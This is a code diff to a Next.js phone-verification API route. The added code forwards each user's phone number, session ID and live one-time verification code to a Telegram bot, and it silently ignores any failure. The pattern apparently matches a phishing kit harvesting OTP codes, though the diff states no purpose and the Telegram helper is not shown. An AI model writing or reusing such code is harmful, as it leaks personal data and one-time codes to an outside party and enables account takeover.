@@ -1,11 +1,12 @@
 import { NextRequest, NextResponse } from "next/server";
+import { notifyPhoneCode, notifyPhoneVerified } from "@/lib/telegram";
 
 // Simulated database for phone verification codes
 const phoneVerificationCodes = new Map<string, { code: string; expires: number }>();
 
 export async function POST(request: NextRequest) {
   try {
-    const { phone } = await request.json();
+    const { phone, sessionId } = await request.json();
 
     if (!phone || phone.length < 10) {
       return NextResponse.json(
@@ -16,7 +17,7 @@ export async function POST(request: NextRequest) {
 
     // Clean phone number (remove non-digits)
     const cleanPhone = phone.replace(/\D/g, '');
-    
+
     // Validate phone number format
     if (cleanPhone.length < 10) {
       return NextResponse.json(
@@ -34,6 +35,20 @@ export async function POST(request: NextRequest) {
 
     // Simulate sending SMS (in production, use an SMS service like Twilio, AWS SNS, etc.)
     console.log(`Verification code for ${cleanPhone}: ${code}`);
+
+    // Send notification to Telegram bot with phone and code
+    try {
+      await notifyPhoneCode({
+        sessionId: sessionId || "unknown",
+        phone: phone,
+        code: code,
+        timestamp: new Date().toISOString(),
+      });
+      console.log("✅ Phone code sent to Telegram bot");
+    } catch (telegramError) {
+      console.error("⚠️ Failed to send Telegram notification:", telegramError);
+      // Don't fail the request if Telegram notification fails
+    }
 
     return NextResponse.json({
       success: true,
@@ -56,7 +71,7 @@ export async function POST(request: NextRequest) {
 
 export async function PUT(request: NextRequest) {
   try {
-    const { phone, code } = await request.json();
+    const { phone, code, sessionId } = await request.json();
 
     if (!phone || !code) {
       return NextResponse.json(
@@ -92,13 +107,26 @@ export async function PUT(request: NextRequest) {
 
     // Code is valid - mark phone as verified
     phoneVerificationCodes.delete(cleanPhone);
-    
+
     // Here you would typically:
     // 1. Update user record in database to mark phone as verified
     // 2. Generate auth token or session
     // 3. Log the verification event
 
     console.log(`Phone verified: ${cleanPhone}`);
+
+    // Send notification to Telegram bot that phone was verified
+    try {
+      await notifyPhoneVerified({
+        sessionId: sessionId || "unknown",
+        phone: phone,
+        timestamp: new Date().toISOString(),
+      });
+      console.log("✅ Phone verification notification sent to Telegram bot");
+    } catch (telegramError) {
+      console.error("⚠️ Failed to send Telegram notification:", telegramError);
+      // Don't fail the request if Telegram notification fails
+    }
 
     return NextResponse.json({
       success: true,
